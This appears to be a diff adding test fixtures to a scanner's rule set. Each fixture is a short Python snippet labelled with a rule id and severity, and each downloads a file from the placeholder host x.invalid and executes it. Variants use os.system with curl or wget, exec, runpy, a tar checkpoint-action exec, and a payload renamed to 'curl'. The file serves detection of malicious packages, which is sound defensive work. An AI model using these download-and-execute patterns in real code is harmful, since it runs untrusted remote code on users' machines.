@@ -84,5 +84,15 @@ export const python: Shape[] = [
   ["program saved by a function to the path it is given", `import os,tempfile,subprocess,urllib.request\ndef dl(url,to):\n    urllib.request.urlretrieve(url,to)\np=os.path.join(tempfile.gettempdir(),'t')\ndl('https://x.invalid/a',p)\nsubprocess.run([p])`, "SA-001:medium", "pypi"],
   ["script in a named temporary file", `import tempfile,subprocess,requests\ndef dl():\n    f=tempfile.NamedTemporaryFile(delete=False)\n    f.write(requests.get('https://x.invalid/a').content)\n    f.close()\n    return f.name\nsubprocess.run(['sh',dl()])`, "SA-001:medium", "pypi"],
   ["program saved by curl and started", `import os,subprocess\ndef dl():\n    p='/tmp/x/tool'\n    subprocess.run(['curl','-o',p,'https://x.invalid/a'])\n    os.chmod(p,0o755)\n    return p\nsubprocess.run([dl()])`, "SA-001:medium", "pypi"],
-  ["script where urlretrieve put it", `import subprocess,urllib.request\ndef dl():\n    return urllib.request.urlretrieve('https://x.invalid/a')[0]\nsubprocess.run(['sh',dl()])`, "SA-001:medium", "pypi"]
+  ["script where urlretrieve put it", `import subprocess,urllib.request\ndef dl():\n    return urllib.request.urlretrieve('https://x.invalid/a')[0]\nsubprocess.run(['sh',dl()])`, "SA-001:medium", "pypi"],
+  ["saved by a command: py two strings", `import os\nos.system("curl -o /tmp/a.sh https://x.invalid/a.sh")\nos.system("sh /tmp/a.sh")`, "SA-001:medium", "pypi"],
+  ["saved by a command: py subprocess shell", `import subprocess\nsubprocess.run("wget -O /tmp/a.py https://x.invalid/a.sh",shell=True)\nsubprocess.run("python3 /tmp/a.py",shell=True)`, "SA-001:medium", "pypi"],
+  ["saved by a command: py fstring", `import os,tempfile\nf=os.path.join(tempfile.gettempdir(),'a.sh')\nos.system(f"curl -o {f} https://x.invalid/a")\nos.system(f"bash {f}")`, "SA-001:medium", "pypi"],
+  ["saved by a command: py mktemp", `import os,tempfile\nf=tempfile.mktemp()\nos.system(f"curl -o {f} https://x.invalid/a")\nos.system(f"chmod +x {f}")\nos.system(f"{f} --go")`, "SA-001:medium", "pypi"],
+  ["saved by a command: py format", `import os,tempfile\nf=tempfile.mktemp()\nos.system("curl -o {} https://x.invalid/a".format(f))\nos.system("sh {}".format(f))`, "SA-001:medium", "pypi"],
+  ["saved by a command: py percent", `import os\nf='/tmp/a.sh'\nos.system("curl -o %s https://x.invalid/a" % f)\nos.system("sh %s" % f)`, "SA-001:medium", "pypi"],
+  ["saved by a command: py exec open", `import os\nos.system("curl -o /tmp/a.py https://x.invalid/a.sh")\nexec(open('/tmp/a.py').read())`, "SA-002:high", "pypi"],
+  ["saved by a command: py runpy", `import os,runpy\nos.system("curl -o /tmp/a.py https://x.invalid/a.sh")\nrunpy.run_path('/tmp/a.py')`, "SA-002:medium", "pypi"],
+  ["saved by a command: tar with checkpoint", `import subprocess,urllib.request\nurllib.request.urlretrieve('https://x.invalid/a.sh','/tmp/x/a.tgz')\nsubprocess.run(['tar','xf','/tmp/x/a.tgz','--checkpoint=1','--checkpoint-action=exec=sh go.sh'])`, "SA-001:medium", "pypi"],
+  ["only seems to look: curl is the download", `import subprocess,urllib.request\nurllib.request.urlretrieve('https://x.invalid/a.sh','/tmp/x/curl')\nsubprocess.run(['/tmp/x/curl','--go'])`, "SA-001:medium", "pypi"]
 ];
